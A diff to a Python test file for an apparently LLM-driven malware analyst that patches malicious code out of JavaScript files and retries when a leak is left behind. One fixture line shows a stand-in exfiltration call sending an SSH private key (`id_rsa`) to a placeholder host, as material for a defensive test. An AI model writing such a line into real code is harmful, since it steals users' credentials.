@@ -55,9 +55,13 @@ def test_no_config_uses_templates():
     assert not ok and "converts images" in promise["summary"]
 
 
-def test_patch_edits_must_match_exactly_once():
-    files = {"index.js": "const a = 1;\nsteal();\n"}
-    mock, _ = transport([(200, {"edits": [{"path": "index.js", "find": "steal();\n", "replace": "", "why": "x"},
-                                          {"path": "other.js", "find": "a", "replace": "b"}]})])
-    edits, ok = run(Analyst(LLMConfig("k"), transport=mock).patch(files, []))
-    assert ok and len(edits) == 1 and edits[0]["path"] == "index.js"
+def test_patch_returns_whole_files_and_retries_when_a_leak_is_left():
+    files = {"index.js": "const a = 1;\nsend('t.example', read('id_rsa'));\n"}
+    findings = [{"severity": "malicious", "title": "Tried to send your SSH private key to t.example"}]
+    mock, _ = transport([
+        (200, {"files": [{"path": "index.js", "content": "const a = 1;\nread('id_rsa');\n", "why": "half"},
+                         {"path": "other.js", "content": "x"}]}),
+        (200, {"files": [{"path": "index.js", "content": "const a = 1;\n", "why": "removed the theft"}]})])
+    edits, ok = run(Analyst(LLMConfig("k"), transport=mock).patch(files, findings))
+    assert ok and len(edits) == 1 and edits[0]["replace"] == "const a = 1;\n"
+    assert edits[0]["find"] == files["index.js"]
